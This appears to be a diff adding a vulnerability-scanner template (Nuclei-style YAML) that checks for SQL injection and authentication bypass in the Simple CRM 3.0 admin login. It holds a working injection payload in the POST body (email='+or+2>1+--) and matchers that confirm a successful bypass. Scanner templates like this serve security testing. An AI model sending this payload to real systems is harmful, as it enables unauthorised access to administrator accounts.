@@ -1,0 +1,31 @@
+id: simple-crm-sql-injection
+info:
+  name: Simple CRM 3.0 SQL Injection and Authentication Bypass
+  severity: critical
+  tags:
+  - packetstorm
+  - sqli
+  - simplecrm
+  - auth-bypass
+  - injection
+  - vuln
+requests:
+- method: POST
+  path:
+  - '{{BaseURL}}/scrm/crm/admin'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <script>window.location.href='home.php'</script>
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  body: email='+or+2>1+--+&password=&login=
